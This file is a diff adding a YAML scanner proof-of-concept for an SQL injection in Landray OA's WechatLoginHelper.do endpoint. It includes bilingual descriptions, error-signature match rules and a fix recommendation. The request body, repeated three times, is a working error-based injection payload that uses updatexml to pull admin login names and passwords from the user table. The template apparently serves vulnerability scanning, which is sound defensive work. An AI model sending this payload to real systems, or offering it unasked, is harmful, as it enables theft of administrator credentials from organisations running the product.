@@ -1,0 +1,108 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0394
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /third/wechat/wechatLoginHelper.do
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: method=edit&openid=&nickname=&image=&uid=123'and updatexml(1,concat('~',(select concat('~',test.fdLoginName,'~',test.fdPassword,'~') from com.landray.kmss.sys.organization.model.SysOrgPerson test where test.fdLoginName like '%25admin12%25'),'~'),1)=1-- '
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - landray
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA-WechatLoginHelper.do存在SQL注入漏洞
+    Description: |-
+      ```
+      POST /third/wechat/wechatLoginHelper.do HTTP/1.1
+      Host: xxx.xxx.xxx.xxx
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_12_6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/84.0.850.132 Safari/537.36
+      Content-Length: 254
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip
+
+      method=edit&openid=&nickname=&image=&uid=123'and updatexml(1,concat('~',(select concat('~',test.fdLoginName,'~',test.fdPassword,'~') from com.landray.kmss.sys.organization.model.SysOrgPerson test where test.fdLoginName like '%25admin12%25'),'~'),1)=1-- '
+      ```
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：app="Landray-OA系统"
+  en:
+    Name: Landray OA-WechatLoginHelper.do SQL Injection
+    Description: |-
+      ```
+      POST /third/wechat/wechatLoginHelper.do HTTP/1.1
+      Host: xxx.xxx.xxx.xxx
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_12_6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/84.0.850.132 Safari/537.36
+      Content-Length: 254
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip
+
+      method=edit&openid=&nickname=&image=&uid=123'and updatexml(1,concat('~',(select concat('~',test.fdLoginName,'~',test.fdPassword,'~') from com.landray.kmss.sys.organization.model.SysOrgPerson test where test.fdLoginName like '%25admin12%25'),'~'),1)=1-- '
+      ```
+      The injected payload causes a database error; it is judged when the response body exhibits database error signatures — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      No match when the application shows a uniform error page or disables detailed errors (use a boolean-based or time-based blind template instead); the error signature list can be added to or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable verbose database error output and return a unified error page in production.
+    AffectedProducts: 'Fingerprint: app="Landray-OA系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
